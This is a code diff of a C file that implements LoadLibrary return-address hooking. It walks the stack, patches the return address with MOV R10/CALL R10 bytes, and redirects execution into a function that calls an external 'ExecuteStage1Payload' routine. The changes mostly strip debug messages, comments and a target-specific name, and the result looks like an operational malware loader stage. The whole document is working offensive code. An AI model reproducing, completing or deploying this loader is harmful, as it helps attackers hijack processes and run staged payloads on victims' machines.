@@ -1,7 +1,6 @@
 // control_flow.c — LoadLibrary Control Flow Redirection
 // Source: https://github.com/TheEnergyStory/LoadLibraryControlFlowRedirection
 // License: BSD-3-Clause
-// Technique: stack walk + return address hook + MOV R10; CALL R10
 #include "global.h"
 
 #ifdef ENABLE_CONTROL_FLOW_REDIRECT
@@ -9,7 +8,6 @@
 LPVOID   g_lpSavedBytes = NULL;
 UINT_PTR g_pReturnLoadLibrary = 0;
 UINT_PTR g_pTargetAddress = 0;
-// g_pNearTargetAddress is defined in target.asm (.data section)
 
 typedef PVOID(__stdcall* PSYM_FUNCTION_TABLE_ACCESS64)(HANDLE, DWORD64);
 typedef DWORD64(__stdcall* PSYM_GET_MODULE_BASE64)(HANDLE, DWORD64);
@@ -21,7 +19,7 @@ typedef struct {
 static BOOL GetDbgHelpFunctionPointers(DbgHelpFunctions* out) {
     if (!out) return FALSE;
     HMODULE hDbg = LoadLibraryA("dbghelp.dll");
-    if (!hDbg) { DebugLogEx("[-] Could not load dbghelp.dll", TRUE); return FALSE; }
+    if (!hDbg) return FALSE;
     out->pSymFunctionTableAccess64 = (PSYM_FUNCTION_TABLE_ACCESS64)GetProcAddress(hDbg, "SymFunctionTableAccess64");
     out->pSymGetModuleBase64       = (PSYM_GET_MODULE_BASE64)GetProcAddress(hDbg, "SymGetModuleBase64");
     return (out->pSymFunctionTableAccess64 && out->pSymGetModuleBase64);
@@ -36,19 +34,13 @@ UINT_PTR GetLoadLibraryReturnAddress() {
     HANDLE hProcess = GetCurrentProcess();
     HANDLE hThread  = GetCurrentThread();
 
-    if (!GetDbgHelpFunctionPointers(&funcs)) {
-        DebugLog("[-] Failed to resolve dbghelp functions");
-        return 0;
-    }
+    if (!GetDbgHelpFunctionPointers(&funcs)) return 0;
 
     CONTEXT context = { 0 };
     context.ContextFlags = CONTEXT_FULL;
     RtlCaptureContext(&context);
 
-    if (!SymInitialize(hProcess, NULL, TRUE)) {
-        DebugLogEx("[-] SymInitialize failed", TRUE);
-        return 0;
-    }
+    if (!SymInitialize(hProcess, NULL, TRUE)) return 0;
 
     STACKFRAME64 sf = { 0 };
     sf.AddrPC.Offset    = context.Rip;    sf.AddrPC.Mode    = AddrModeFlat;
@@ -79,7 +71,6 @@ UINT_PTR GetLoadLibraryReturnAddress() {
 
         for (int i = 0; i < 4; i++) {
             if (strcmp(name, szLoadLibraries[i]) == 0) {
-                DebugLog("[+] Found LoadLibrary return address");
                 result = sf.AddrReturn.Offset;
                 break;
             }
@@ -104,7 +95,6 @@ LPVOID SaveOriginalBytes(LPCVOID lpAddr, SIZE_T cbSize) {
     free(lpTemp);
     if (err != 0) { free(lpFinal); return NULL; }
 
-    DebugLog("[+] Saved original bytes at return address");
     return lpFinal;
 }
 
@@ -115,7 +105,6 @@ LPVOID SearchTargetAddress(LPCVOID lpStart) {
     UINT_PTR addr = (UINT_PTR)lpStart;
     for (SIZE_T i = 0; i < sizeof(buf); i++) {
         if (buf[i] == 0x50 && i + 1 < sizeof(buf) && buf[i + 1] == 0x56) {
-            DebugLog("[+] Found opcode 0x50 0x56 (PUSH RAX, PUSH RSI)");
             return (LPVOID)addr;
         }
         addr++;
@@ -127,17 +116,16 @@ BOOL HookAtAddress(LPVOID lpPatch, LPVOID pTarget) {
     DWORD dwOld;
     if (!VirtualProtect(lpPatch, 13, PAGE_EXECUTE_READWRITE, &dwOld)) return FALSE;
 
-    // MOV R10, <target>
+    // MOV R10, <target>; CALL R10
     *(WORD*)((UINT_PTR)lpPatch) = 0xBA49;
     *(UINT_PTR*)((UINT_PTR)lpPatch + 2) = (UINT_PTR)g_pTargetAddress;
-    // CALL R10
     *(BYTE*)((UINT_PTR)lpPatch + 10) = 0x41;
     *(BYTE*)((UINT_PTR)lpPatch + 11) = 0xFF;
     *(BYTE*)((UINT_PTR)lpPatch + 12) = 0xD2;
 
     DWORD dwDummy;
     VirtualProtect(lpPatch, 13, dwOld, &dwDummy);
-    DebugLog("[+] Hooked return address (MOV R10 + CALL R10)");
+    DebugLog("[+] Hooked return address");
     return TRUE;
 }
 
@@ -152,16 +140,14 @@ BOOL UnhookAtAddress(LPCVOID lpSaved, LPVOID lpPatch, SIZE_T cbSize) {
     VirtualProtect(lpPatch, cbSize, dwOld, &dwDummy);
     free(lpTemp);
 
-    if (err == 0) DebugLog("[+] Restored original bytes (unhook)");
     return (err == 0);
 }
 
-// Forward declaration — defined in dllmain.c
 extern void ExecuteStage1Payload(void);
 
 VOID MainRedirectTargetFunction() {
-    DebugLog("=== Control flow redirected (Qtupnngh 2nd call) ===");
+    DebugLog("=== Control flow redirected ===");
     ExecuteStage1Payload();
 }
 
-#endif // ENABLE_CONTROL_FLOW_REDIRECT
+#endif
